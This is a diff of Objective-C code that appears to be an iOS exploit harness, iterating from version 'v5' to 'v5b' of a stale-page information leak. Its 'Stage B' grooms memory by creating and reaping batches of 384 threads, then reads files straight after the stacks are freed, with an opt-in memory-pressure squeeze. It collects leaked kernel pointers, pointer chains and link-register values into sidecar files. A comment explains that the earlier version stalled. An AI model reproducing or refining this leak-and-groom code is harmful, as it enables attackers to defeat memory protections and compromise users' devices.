@@ -94,7 +94,7 @@ static uint64_t p201_avail_bytes(void) {
 #endif
 }
 
-#define P201_BUILD     @"p201-lzfse-stalepage-v5-stackflush-lrs"
+#define P201_BUILD     @"p201-lzfse-stalepage-v5b-nosqueeze30"
 #define P201_MAGIC     0x636d7066u   /* LE bytes 'fpmc' */
 #define P201_TYPE11    11u
 #define P201_TYPE1     1u
@@ -469,9 +469,15 @@ static void p201_read_burst(NSString *path, const uint8_t *plain, NSMutableStrin
 
     /* ---- B: ARM-GATED stack-park groom + immediate reclaim ---- */
     if (armB && paths.count > 0) {
-        L(@"[B] v5 ARMED: 5 rounds x 384 join-reaped threads; reads run IMMEDIATELY after stack free (before squeeze) AND after a 5.5s squeeze; sidecars flushed EVERY round:");
+        /* v5b: v5 STALLED inside round 0 right after [B-r0-imm] (log static for >60s, app alive and
+         * dispatching touch events on main thread -> worker blocked in squeeze/post-squeeze pread).
+         * Squeeze is now OPT-IN via p201_squeeze_arm.txt; default = 30 fast rounds of burst+immediate
+         * reads with NO memory-pressure window, flushing after EVERY round. */
+        BOOL doSqueeze = [fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p201_squeeze_arm.txt"]] && ![fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p201_noarm.txt"]];
+        int nRounds = doSqueeze ? 5 : 30;
+        L([NSString stringWithFormat:@"[B] v5b ARMED: %d rounds x 384 join-reaped threads; squeeze=%@; IMMEDIATE post-free reads each round, sidecars flushed EVERY round", nRounds, doSqueeze ? @"ON (p201_squeeze_arm.txt)" : @"OFF by default"]);
         if (g_p201_lfd >= 0) fsync(g_p201_lfd);
-        for (int round = 0; round < 5; round++) {
+        for (int round = 0; round < nRounds; round++) {
             if ([fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p201_noarm.txt"]]) {
                 L(@"[B] p201_noarm.txt present mid-run — stopping Stage B cleanly (sidecars already flushed).");
                 break;
@@ -484,11 +490,11 @@ static void p201_read_burst(NSString *path, const uint8_t *plain, NSMutableStrin
                 p201_read_burst(paths[pi], plain, log, L, &bst, [NSString stringWithFormat:@"[B-r%d-imm-c%@]", round, cutsUsed[pi]], 16, bestPage, allLR);
             }
             p201_flush_sidecars(docs, bestPage, allLR);
-            L([NSString stringWithFormat:@"[B-r%d-imm] immediate summary: maxKp=%d bestChain=%d chainPages=%d uniqueLRSoFar=%lu", round, bst.bestKptrs, bst.bestChain, bst.totalChainPages, (unsigned long)allLR.count]);
+            L([NSString stringWithFormat:@"[B-r%d-imm] summary (+%llums): maxKp=%d bestChain=%d chainPages=%d uniqueLRSoFar=%lu", round, (unsigned long long)p201_ms(), bst.bestKptrs, bst.bestChain, bst.totalChainPages, (unsigned long)allLR.count]);
             if (g_p201_lfd >= 0) fsync(g_p201_lfd);
 
             size_t sqSize = 0;
-            if (avail0 >= 400ULL * 1024 * 1024) {
+            if (doSqueeze && avail0 >= 400ULL * 1024 * 1024) {
                 size_t want = (size_t)(avail0 * 22 / 100);
                 if (want > 80UL * 1024 * 1024) want = 80UL * 1024 * 1024;
                 sqSize = (want / 16384UL) * 16384UL;
@@ -496,7 +502,7 @@ static void p201_read_burst(NSString *path, const uint8_t *plain, NSMutableStrin
             volatile uint8_t *sq = sqSize ? (volatile uint8_t *)malloc(sqSize) : NULL;
             if (sqSize && !sq) sqSize = 0;
             uint64_t minAvail = avail0;
-            if (sq) {
+            if (sq && doSqueeze) {
                 size_t pagesCnt = sqSize / 16384UL;
                 size_t perTick = pagesCnt / 110u ? pagesCnt / 110u : 1u;
                 size_t cursor = 0;
@@ -511,10 +517,10 @@ static void p201_read_burst(NSString *path, const uint8_t *plain, NSMutableStrin
                     }
                     usleep(50 * 1000);
                 }
-            } else {
+            } else if (doSqueeze) {
                 usleep(5500 * 1000);
             }
-            for (NSUInteger pi = 0; pi < paths.count; pi++) {
+            if (doSqueeze) for (NSUInteger pi = 0; pi < paths.count; pi++) {
                 p201_read_burst(paths[pi], plain, log, L, &bst, [NSString stringWithFormat:@"[B-r%d-sq-c%@]", round, cutsUsed[pi]], 16, bestPage, allLR);
             }
             if (sq) free((void *)sq);
@@ -523,7 +529,7 @@ static void p201_read_burst(NSString *path, const uint8_t *plain, NSMutableStrin
             }
             p201_flush_sidecars(docs, bestPage, allLR);
             L([NSString stringWithFormat:@"[B] round %d DONE (parked=%d, squeezeMB=%zu, minAvailMB=%llu, chainBest=%d, uniqueLRs=%lu) — sidecars flushed",
-               round, burstMade, sqSize / (1024*1024), (unsigned long long)(minAvail/(1024*1024)), bst.bestChain, (unsigned long)allLR.count]);
+               round, burstMade, doSqueeze ? sqSize / (1024*1024) : 0, (unsigned long long)(minAvail/(1024*1024)), bst.bestChain, (unsigned long)allLR.count]);
             if (g_p201_lfd >= 0) fsync(g_p201_lfd);
         }
     } else if (!armB) {
